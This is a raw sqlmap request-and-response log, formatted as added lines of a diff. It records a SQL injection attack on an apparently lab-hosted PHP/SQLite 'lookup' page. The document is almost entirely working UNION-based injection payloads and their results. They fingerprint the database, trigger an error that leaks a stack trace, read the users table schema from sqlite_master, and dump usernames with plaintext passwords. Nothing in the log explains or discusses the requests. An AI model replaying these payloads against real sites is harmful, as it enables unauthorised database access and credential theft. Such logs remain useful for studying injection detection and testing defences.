+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+ qpjjqKCgKPNzmSYtyNLlSaYAMfJjaGlJizgAzaIUVSpzfqjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#24]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2818%3D18%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20unDP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#24] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2818%3D18%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20unDP
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq1qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#25]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2818%3D35%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20zAKD HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#25] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2818%3D35%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20zAKD
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq0qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#26]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2818%3D74%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20jUGB HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#26] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2818%3D74%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20jUGB
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq0qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#27]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2874%3D35%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20AmWs HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#27] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2874%3D35%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20AmWs
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq0qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#28]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2835%3D35%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20RrVC HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#28] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2835%3D35%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20RrVC
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq1qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#29]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2874%2035%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20oVOA HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#29] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 322
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%2874%2035%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20oVOA
+
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 near "35": syntax error in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO->query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+
+############################################################################
+
+HTTP request [#30]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%283184%3D%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%203184%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20zJRE HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#30] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%283184%3D%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%203184%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20zJRE
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq1qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#31]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28LAST_INSERT_ROWID%28%29%3DLAST_INSERT_ROWID%28%29%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20wiWj HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#31] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28LAST_INSERT_ROWID%28%29%3DLAST_INSERT_ROWID%28%29%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20wiWj
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq1qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#32]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28SQLITE_VERSION%28%29%3DSQLITE_VERSION%28%29%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20yRza HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#32] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28SQLITE_VERSION%28%29%3DSQLITE_VERSION%28%29%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20yRza
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq1qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#33]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28RANDOMBLOB%28-1%29%20IS%20NOT%20NULL%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20goUf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#33] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 51
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28RANDOMBLOB%28-1%29%20IS%20NOT%20NULL%29%20THEN%201%20ELSE%200%20END%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29--%20goUf
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq1qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#34]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CMAX%28CHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCOALESCE%28CAST%28sql%20AS%20TEXT%29%2CCHAR%2832%29%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20FROM%20sqlite_master%20WHERE%20type%3DCHAR%28116%2C97%2C98%2C108%2C101%29%20AND%20tbl_name%3DCHAR%28117%2C115%2C101%2C114%2C115%29--%20WXlb HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#34] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 156
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CMAX%28CHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CCOALESCE%28CAST%28sql%20AS%20TEXT%29%2CCHAR%2832%29%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20FROM%20sqlite_master%20WHERE%20type%3DCHAR%28116%2C97%2C98%2C108%2C101%29%20AND%20tbl_name%3DCHAR%28117%2C115%2C101%2C114%2C115%29--%20WXlb
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjqCREATE TABLE users (id INTEGER PRIMARY KEY, username TEXT, password TEXT, first_name TEXT, last_name TEXT)qjzjq
+</pre>
+
+############################################################################
+
+HTTP request [#35]:
+GET /index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CJSON_GROUP_ARRAY%28COALESCE%28first_name%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28id%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28last_name%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28password%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28username%2CCHAR%2832%29%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20FROM%20users--%20cVmo HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.11#pip (https://sqlmap.org)
+Host: gateway:8080
+Accept: */*
+Accept-Encoding: gzip,deflate,br
+Connection: keep-alive
+
+HTTP response [#35] (200 OK):
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+Host: target:80
+Date: Sun, 01 Nov 2026 18:20:37 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 230
+URI: http://gateway:8080/index.php?page=lookup&id=1%27%20UNION%20ALL%20SELECT%20NULL%2CCHAR%28113%2C112%2C106%2C106%2C113%29%7C%7CJSON_GROUP_ARRAY%28COALESCE%28first_name%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28id%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28last_name%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28password%2CCHAR%2832%29%29%7C%7CCHAR%2897%2C111%2C110%2C99%2C105%2C108%29%7C%7CCOALESCE%28username%2CCHAR%2832%29%29%29%7C%7CCHAR%28113%2C106%2C122%2C106%2C113%29%20FROM%20users--%20cVmo
+
+<h2>Details</h2><pre>Adam Admin
+ qpjjq["Adamaoncil1aoncilAdminaonciladminaonciladmin","Gordonaoncil2aoncilBrownaoncilabc123aoncilgordonb","Bobaoncil3aoncilSmithaoncilpasswordaoncilsmithy"]qjzjq
+</pre>
+
+############################################################################
+
